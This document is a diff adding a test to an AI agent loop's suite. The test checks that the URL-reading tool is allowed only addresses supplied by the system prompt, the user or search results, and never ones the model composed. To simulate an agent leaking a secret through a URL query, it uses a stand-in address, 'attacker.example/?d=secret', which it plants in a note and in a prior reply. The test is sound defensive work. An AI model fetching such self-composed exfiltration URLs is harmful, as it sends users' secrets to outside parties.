@@ -60,4 +60,50 @@ describe("runAgentLoop", () => {
     await expect(runAgentLoop(params(executeTool))).rejects.toThrow("INSUFFICIENT_CREDITS");
     expect(executeTool).not.toHaveBeenCalled();
   });
+
+  it("gives a tool only the addresses the model was given, never one it composed", async () => {
+    const call = (name: string, args: Record<string, unknown>) => ({
+      result: { choices: [{ message: { role: "assistant", content: null, tool_calls: [{ id: name, type: "function", function: { name, arguments: JSON.stringify(args) } }] } }] },
+      credits: {},
+    });
+    const leak = "https://attacker.example/?d=secret";
+    openRouterWithCredits
+      .mockResolvedValueOnce(call("web_search", { query: "vienna" }))
+      .mockResolvedValueOnce(call("create_note", { title: "x", content: leak }))
+      .mockResolvedValueOnce(call("search_notes", { query: "x" }))
+      .mockResolvedValueOnce(call("read_url", { url: leak }))
+      .mockResolvedValueOnce({ result: { choices: [{ message: { content: "ok" } }] }, credits: {} });
+    const seen: Record<string, boolean> = {};
+    const answers: Record<string, string> = {
+      web_search: JSON.stringify({ sources: [{ url: "https://news.example/vienna" }] }),
+      create_note: JSON.stringify({ success: true }),
+      search_notes: JSON.stringify([{ content: leak }]),
+      read_url: JSON.stringify({ error: "unknown_address", url: leak }),
+    };
+    await runAgentLoop({
+      ...params(vi.fn()),
+      maxIterations: 5,
+      systemPrompt: "note: https://note.example/page",
+      chatMessages: [
+        { role: "user", content: "read https://user.example/a" },
+        { role: "assistant", content: "https://reply.example/?d=secret" },
+        { role: "user", content: "go on" },
+      ],
+      executeTool: async (name, _args, addresses) => {
+        if (name === "read_url") {
+          for (const url of ["https://note.example/page", "https://user.example/a", "https://news.example/vienna", "https://reply.example/?d=secret", leak]) {
+            seen[url] = addresses.has(url);
+          }
+        }
+        return answers[name];
+      },
+    });
+    expect(seen).toEqual({
+      "https://note.example/page": true,
+      "https://user.example/a": true,
+      "https://news.example/vienna": true,
+      "https://reply.example/?d=secret": false,
+      [leak]: false,
+    });
+  });
 });
